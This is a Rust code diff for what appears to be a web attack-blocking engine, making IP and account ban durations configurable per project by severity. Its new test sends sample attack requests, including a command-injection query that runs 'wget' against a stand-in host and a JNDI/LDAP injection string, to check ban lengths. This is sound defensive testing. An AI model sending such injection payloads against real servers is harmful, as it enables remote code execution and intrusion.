@@ -24,8 +24,8 @@ use crate::{
     secrets::Secrets,
     stats::{Done, Seen, Stats, clip, device_of, route_of},
     store::{
-        self, Access, AccountBlock, Action, AppSettings, Block, DAY, Event, HOUR, MINUTE, Store,
-        Turns, now,
+        self, Access, AccountBlock, Action, AppSettings, Bans, Block, DAY, Event, HOUR, MINUTE,
+        Store, Turns, now,
     },
     tools::Scene,
 };
@@ -745,6 +745,17 @@ impl Engine {
         let store = self.store();
         let own = store.state.apps.get(&app.id);
         own.and_then(|o| o.flood_by).unwrap_or(app.flood_by)
+    }
+
+    /// Cuánto duran sus bloqueos.
+    pub fn bans(&self, app: &str) -> Bans {
+        let store = self.store();
+        store
+            .state
+            .apps
+            .get(app)
+            .map(|o| o.bans)
+            .unwrap_or_default()
     }
 
     /// El tamaño máximo del proyecto en MB; `None` si la regla está apagada.
@@ -1940,7 +1951,7 @@ impl Engine {
         ![rules::FLOOD, rules::IDENTITY].contains(&kind) && limits_of(r).attacks == Cap::Never
     }
 
-    /// Bloquea la IP lo que dura cada cosa (`rules::ban_days`): por un ataque, en todos los proyectos y más tiempo si ya
+    /// Bloquea la IP lo que dura cada cosa (`rules::severity`): por un ataque, en todos los proyectos y más tiempo si ya
     /// había pasado; por lo que cada proyecto decide, solo en él.
     fn ban(&self, r: &Request, client: IpNet, rule: &str, kind: &str, detail: String, body: bool) {
         if self.spared(r, kind) {
@@ -1956,15 +1967,17 @@ impl Engine {
             self.reputation.report(client, kind);
         }
         let at = now();
-        let until = rules::ban_days(rule, kind, body).map(|days| {
-            // un exceso puede ser una oficina entera: repetirlo no lo alarga
-            let plain = here || [rules::FLOOD, rules::SCAN].contains(&kind);
-            at + if plain {
-                days * DAY
-            } else {
-                self.store().next_ban(&client, days)
-            }
-        });
+        let (bans, severity) = (self.bans(&r.app.id), rules::severity(rule, kind, body));
+        // un exceso puede ser una oficina entera: repetirlo no lo alarga
+        let plain = here || [rules::FLOOD, rules::SCAN].contains(&kind);
+        let first = bans.lasts(severity);
+        let lasts = if plain || first.is_none() {
+            first
+        } else {
+            let again = self.store().fell(&client);
+            bans.repeated(severity, again)
+        };
+        let until = lasts.map(|ms| at + ms);
         let block = Block {
             net: client,
             rule: rule.into(),
@@ -2486,16 +2499,19 @@ impl Engine {
         })
     }
 
-    /// Deja un día por fuera a la cuenta que se pasó, entre por donde entre. Sus IP no: detrás puede haber más gente.
+    /// Deja por fuera a la cuenta que se pasó, entre por donde entre. Sus IP no: detrás puede haber más gente.
     fn shut_flooder(&self, r: &Request, who: &Who, (by, id): (By, String), detail: &str) {
+        let severity = rules::severity(rules::FLOOD, rules::FLOOD, false);
+        let lasts = self.bans(&r.app.id).lasts(severity);
+        let at = now();
         self.store().block_account(AccountBlock {
             app: r.app.id.clone(),
             by,
             id,
             name: by.name(who).cloned(),
             note: detail.into(),
-            at: now(),
-            until: Some(now() + DAY),
+            at,
+            until: lasts.map(|ms| at + ms),
             ips: false,
             hits: 1,
             nets: vec![],
@@ -2715,6 +2731,7 @@ fn detail(uri: &str, sample: &str) -> String {
 #[cfg(test)]
 pub mod tests {
     use super::*;
+    use crate::rules::Severity;
     use crate::store::RouteSettings;
 
     pub fn engine(extra: &str) -> Engine {
@@ -3356,7 +3373,46 @@ pub mod tests {
         e.store().unblock(&net, "a");
         assert_eq!(lasts("1.1.1.1", "/.env"), Some(30));
         // en un cuerpo cabe código pegado en un chat
-        assert_eq!(rules::ban_days("x", "rce", true), Some(1));
+        assert_eq!(rules::severity("x", "rce", true), Severity::Low);
+    }
+
+    #[test]
+    fn cada_proyecto_escoge_cuanto_dura_un_bloqueo() {
+        let e = engine("");
+        let set = |bans: Bans| {
+            let mut store = e.store();
+            store.state.apps.entry("a".into()).or_default().bans = bans;
+        };
+        let lasts = |ip: &str, uri: &str| {
+            go(&e, ip, uri);
+            let mut store = e.store();
+            let b = store.state.blocks.last().unwrap().clone();
+            assert_eq!(b.net, ip::parse_net(ip).unwrap());
+            store.unblock(&b.net, "a");
+            b.until.map(|u| (u - b.at) / HOUR)
+        };
+        set(Bans {
+            medium: 2 * 60,
+            high: Bans::FOREVER,
+            critical: 5 * 60,
+            ..Bans::default()
+        });
+        assert_eq!(lasts("1.1.1.1", "/.env"), Some(2));
+        // repetir no lo vuelve definitivo, aunque el nivel de arriba lo sea
+        assert_eq!(lasts("1.1.1.1", "/.env"), Some(2));
+        assert_eq!(lasts("1.1.1.2", "/?q=1;wget%20http://x.co/a"), Some(5));
+        assert_eq!(lasts("1.1.1.3", "/?a=1&b=${jndi:ldap://x}"), Some(5));
+        // ni lo acorta, si el de arriba dura menos
+        let odd = Bans {
+            low: 50,
+            medium: 20,
+            high: 30,
+            critical: 40,
+        };
+        let minutes = |s, again| odd.repeated(s, again).map(|ms| ms / MINUTE);
+        assert_eq!(minutes(Severity::Low, 9), Some(50));
+        assert_eq!(minutes(Severity::Medium, 1), Some(30));
+        assert_eq!(minutes(Severity::Critical, 9), Some(40));
     }
 
     #[test]
